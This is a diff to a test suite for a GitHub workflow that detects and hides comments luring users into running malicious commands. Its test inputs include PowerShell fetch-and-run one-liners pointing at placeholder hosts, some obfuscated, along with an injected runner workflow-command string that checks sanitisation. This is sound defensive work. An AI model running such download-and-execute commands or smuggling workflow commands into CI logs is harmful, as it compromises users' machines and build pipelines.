@@ -66,6 +66,8 @@ test('findLure: ordinary support text is left alone', () => {
     'Attached logs.zip from the device. My password reset email never arrived.',
     'powershell -ExecutionPolicy Bypass -File .\\install.ps1',
     'Does the policy block mshta and regsvr32 by default?',
+    // Two words of the pair, but far apart in a long report.
+    `The log names iex once.\n${'Another line of the log.\n'.repeat(40)}Later it names irm.`,
     '',
   ];
   for (const text of benign) assert.equal(findLure(text), null, text);
@@ -101,6 +103,7 @@ test('findLure: a GitHub path under this organization is not exempt either', () 
 });
 
 test('findLure: a PowerShell fetch and run split across lines', () => {
+  assert.equal(findLure('iex (\n  irm x.invalid/a\n)')?.rule, 'powershell-download-and-run');
   assert.equal(findLure('$s = irm ("exam{0}.inva{1}" -f "ple","lid")\niex $s')?.rule, 'powershell-download-and-run');
   assert.equal(
     findLure('Run these two:\n\n    $c = (New-Object Net.WebClient).DownloadString($u)\n    Invoke-Expression $c')?.rule,
@@ -139,7 +142,7 @@ const BOT = { __typename: 'Bot', login: 'github-actions' };
 // NOW, which can differ from the event payload; `thread` is what is already
 // posted there. Hiding and posting change that state, so a second delivery sees
 // what the first one did.
-function fakeGitHub({ item = {}, thread = [], pageSize = 100, hideTakesEffect = true, failOn = {} } = {}) {
+function fakeGitHub({ item = {}, thread = [], pageSize = 100, hideTakesEffect = true, hideAnswer, failOn = {} } = {}) {
   const calls = [];
   const state = {
     item: item && {
@@ -160,6 +163,7 @@ function fakeGitHub({ item = {}, thread = [], pageSize = 100, hideTakesEffect = 
       case 'ReadSubject':
         return { node: state.item && { ...state.item } };
       case 'HideComment':
+        if (hideAnswer !== undefined) return hideAnswer;
         if (hideTakesEffect) state.item.isMinimized = true;
         return { minimizeComment: { minimizedComment: { isMinimized: state.item.isMinimized } } };
       case 'ThreadComments': {
@@ -298,6 +302,9 @@ test('handleEvent: a deleted author account does not protect the comment', async
 test('handleEvent: when the current state cannot be read, nothing is hidden or posted and the run fails', async () => {
   for (const options of [
     { failOn: { ReadSubject: Object.assign(new Error('HTTP 502'), { types: [] }) } },
+    // A refusal is not the same as a deleted comment.
+    { failOn: { ReadSubject: Object.assign(new Error('HTTP 200 no'), { types: ['FORBIDDEN'] }) } },
+    { failOn: { ReadSubject: Object.assign(new Error('HTTP 200 slow down'), { types: ['RATE_LIMITED'] }) } },
     // Neither shape says what the comment is now.
     { item: { __typename: 'Commit' } },
     { item: { body: undefined } },
@@ -369,13 +376,20 @@ test('handleEvent: a marker counts only at the start of a comment by the workflo
 });
 
 test('handleEvent: a hide that did not take effect posts nothing and fails', async () => {
-  const github = fakeGitHub({ hideTakesEffect: false });
-  const log = recorder();
-  const result = await run(github, { log });
-  assert.equal(result.action, 'failed');
-  assert.equal(result.errors, 1);
-  assert.deepEqual(github.names(), ['ReadSubject', 'HideComment']);
-  assert.match(log.lines.join('\n'), /ERROR .*#7.*still be visible/u);
+  for (const options of [
+    { hideTakesEffect: false },
+    { hideAnswer: { minimizeComment: null } },
+    { hideAnswer: { minimizeComment: { minimizedComment: null } } },
+    { hideAnswer: {} },
+  ]) {
+    const github = fakeGitHub(options);
+    const log = recorder();
+    const result = await run(github, { log });
+    assert.equal(result.action, 'failed');
+    assert.equal(result.errors, 1);
+    assert.deepEqual(github.names(), ['ReadSubject', 'HideComment']);
+    assert.match(log.lines.join('\n'), /ERROR .*#7.*still be visible/u);
+  }
 });
 
 test('handleEvent: a refused hide posts nothing and fails', async () => {
@@ -406,6 +420,41 @@ test('handleEvent: a failure after the hide is reported, and an unread thread ge
     ? { node: null } : github.graphql(query, variables));
   assert.equal((await run(github, { graphql })).errors, 1);
   assert.equal(notices(github).length, 0);
+});
+
+test('handleEvent: error text from GitHub is made plain on every path', async () => {
+  for (const name of ['ReadSubject', 'HideComment', 'ThreadComments', 'PostIssueNotice']) {
+    const github = fakeGitHub({ failOn: { [name]: new Error('no\n::add-mask::x ##[add-path]y') } });
+    const log = recorder();
+    assert.equal((await run(github, { log })).errors, 1, name);
+    assert.equal(log.lines.length, 1, name);
+    assert.doesNotMatch(log.lines[0], /::|##\[|\n/u, name);
+  }
+});
+
+test('handleEvent: the notice pings every maintainer it was given', async () => {
+  const github = fakeGitHub();
+  await run(github, { notify: ['one', 'two'] });
+  assert.match(notices(github)[0].variables.body, /\n\ncc @one @two$/u);
+});
+
+// The fake above answers by request name, so the text of each request is pinned
+// here. All five were checked against GitHub's published GraphQL schema.
+test('handleEvent: the requests ask GitHub for what the decisions need', async () => {
+  const onIssue = fakeGitHub();
+  await run(onIssue);
+  const onDiscussion = fakeGitHub({ item: { __typename: 'DiscussionComment' } });
+  await run(onDiscussion, { eventName: 'discussion_comment', payload: { discussion, comment: comment() } });
+  const sent = Object.fromEntries([...onIssue.calls, ...onDiscussion.calls]
+    .map(({ name, query }) => [name, query.replace(/\s+/gu, ' ')]));
+  const page = 'comments(last:100,before:$before){nodes{body author{__typename login}} pageInfo{hasPreviousPage startCursor}}';
+  assert.deepEqual(sent, {
+    ReadSubject: 'query ReadSubject($id:ID!){node(id:$id){__typename ...on Comment{body authorAssociation author{__typename login}} ...on Minimizable{isMinimized} }}',
+    HideComment: 'mutation HideComment($id:ID!){minimizeComment(input:{subjectId:$id,classifier:SPAM}){minimizedComment{isMinimized}}}',
+    ThreadComments: `query ThreadComments($id:ID!,$before:String){node(id:$id){ ...on Issue{${page}} ...on PullRequest{${page}} ...on Discussion{${page}} }}`,
+    PostIssueNotice: 'mutation PostIssueNotice($id:ID!,$body:String!){addComment(input:{subjectId:$id,body:$body}){clientMutationId}}',
+    PostDiscussionNotice: 'mutation PostDiscussionNotice($id:ID!,$body:String!){addDiscussionComment(input:{discussionId:$id,body:$body}){clientMutationId}}',
+  });
 });
 
 test('plain: no text can form a command that the runner reads', () => {
@@ -504,21 +553,44 @@ test('script: an unreadable event file fails without repeating its text', () => 
 
 const WORKFLOW = readFileSync(new URL('../workflows/hide-lure-comments.yml', import.meta.url), 'utf8');
 
+const JOBS = Object.fromEntries(WORKFLOW.slice(WORKFLOW.indexOf('\njobs:\n')).split(/\n(?= {2}[\w-]+:\n)/u).slice(1)
+  .map((job) => [/^ {2}([\w-]+):/u.exec(job)[1], job]));
+
 test('workflow: each job can write to one kind of thread only', () => {
-  const jobs = WORKFLOW.slice(WORKFLOW.indexOf('\njobs:\n')).split(/\n(?= {2}[\w-]+:\n)/u).slice(1);
-  const writes = Object.fromEntries(jobs.map((job) => [
-    /^ {2}([\w-]+):/u.exec(job)[1],
-    [...job.matchAll(/^ {6}([\w-]+): write$/gmu)].map((m) => m[1]),
-  ]));
-  assert.deepEqual(writes, {
+  const writes = Object.entries(JOBS).map(([name, job]) => [name, [...job.matchAll(/^ {6}([\w-]+): write$/gmu)].map((m) => m[1])]);
+  assert.deepEqual(Object.fromEntries(writes), {
     issue: ['issues'], 'pull-request': ['pull-requests'], discussion: ['discussions'],
   });
   assert.equal(WORKFLOW.match(/: write$/gmu).length, 3);
+});
+
+test('workflow: new and edited text of every kind reaches the job for its thread', () => {
+  const on = WORKFLOW.slice(WORKFLOW.indexOf('\non:\n'), WORKFLOW.indexOf('\npermissions:'));
+  assert.deepEqual(Object.fromEntries([...on.matchAll(/^ {2}(\w+):\n {4}types: \[(.*)\]$/gmu)].map((m) => [m[1], m[2]])), {
+    issue_comment: 'created, edited', issues: 'opened, edited', discussion_comment: 'created, edited', discussion: 'created, edited',
+  });
+  const conditions = Object.entries(JOBS).map(([name, job]) => [
+    name, /^ {4}if: >-\n((?: {6}.*\n)+)/mu.exec(job)[1].replace(/\s+/gu, ' ').trim(),
+  ]);
+  const human = "github.event.sender.type != 'Bot' && ";
+  assert.deepEqual(Object.fromEntries(conditions), {
+    issue: `${human}(github.event_name == 'issues' || (github.event_name == 'issue_comment' && !github.event.issue.pull_request))`,
+    'pull-request': `${human}github.event_name == 'issue_comment' && github.event.issue.pull_request`,
+    discussion: `${human}(github.event_name == 'discussion' || github.event_name == 'discussion_comment')`,
+  });
+});
+
+test('workflow: runs for one comment wait for each other, and a skipped run takes no place', () => {
+  assert.doesNotMatch(WORKFLOW, /^concurrency:/mu);
+  for (const [name, job] of Object.entries(JOBS)) {
+    assert.match(job, /^ {4}concurrency:\n {6}group: hide-lure-comments-\$\{\{ github\.event\.comment\.node_id \|\| github\.event\.issue\.node_id \|\| github\.event\.discussion\.node_id \}\}\n {6}cancel-in-progress: false$/mu, name);
+  }
 });
 
 test('workflow: actions are pinned by commit and no event text enters a step', () => {
   for (const [, ref] of WORKFLOW.matchAll(/uses:\s*(\S+)/gu)) assert.match(ref, /@[0-9a-f]{40}$/u);
   const runs = [...WORKFLOW.matchAll(/^\s*run:\s*(.+)$/gmu)].map((m) => m[1]);
   assert.deepEqual([...new Set(runs)], ['node .github/scripts/hide-lure-comments.mjs']);
+  assert.equal(WORKFLOW.match(/^ {10}sparse-checkout: \.github\/scripts\/hide-lure-comments\.mjs$/gmu).length, 3);
   assert.doesNotMatch(WORKFLOW, /github\.event\.[\w.]*(?:body|title|login)/u);
 });
